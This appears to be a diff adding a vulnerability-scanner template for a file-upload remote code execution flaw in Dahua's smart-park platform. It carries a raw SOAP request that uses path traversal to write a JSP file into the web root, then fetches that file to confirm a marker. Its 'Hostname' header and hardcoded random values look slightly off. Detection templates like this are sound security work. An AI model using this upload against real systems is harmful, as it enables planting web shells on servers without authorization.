@@ -1,0 +1,41 @@
+id: dahua-bitmap-fileupload
+name: Dahua Bitmap - File Upload Remote Code Execution
+author: DhiyaneshDK
+severity: critical
+tags:
+- dahua
+- file-upload
+- rce
+- intrusive
+- vuln
+- nuclei
+references:
+- https://github.com/wy876/POC/blob/main/%E5%A4%A7%E5%8D%8E%E6%99%BA%E6%85%A7%E5%9B%AD%E5%8C%BA%E7%BB%BC%E5%90%88%E7%AE%A1%E7%90%86%E5%B9%B3%E5%8F%B0bitmap%E6%8E%A5%E5%8F%A3%E5%AD%98%E5%9C%A8%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E.md
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  randstr: B4E07tQfTT31L2RI
+  rand_str: B4E07tQfTT31L2RI
+  cmd: anppcXlu
+requests:
+- raw:
+  - "POST /emap/webservice/gis/soap/bitmap HTTP/1.1\nHostname: {{Host}}\nContent-Type: \"text/xml; charset=utf-8\"\n\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:res=\"http://response.webservice.bitmap.mapbiz.emap.dahuatech.com/\">\n    <soapenv:Header/>\n        <soapenv:Body>\n                <res:uploadPicFile>\n                    <arg0>\n                    <picPath>/../B4E07tQfTT31L2RI.jsp</picPath>\n                    </arg0>\n                    <arg1>anppcXlu</arg1>\n                </res:uploadPicFile>\n        </soapenv:Body>\n</soapenv:Envelope>"
+  redirects: false
+- raw:
+  - 'GET /upload/B4E07tQfTT31L2RI.jsp HTTP/1.1
+
+    Hostname: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - jziqyn
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_1, "<soap:Envelope")
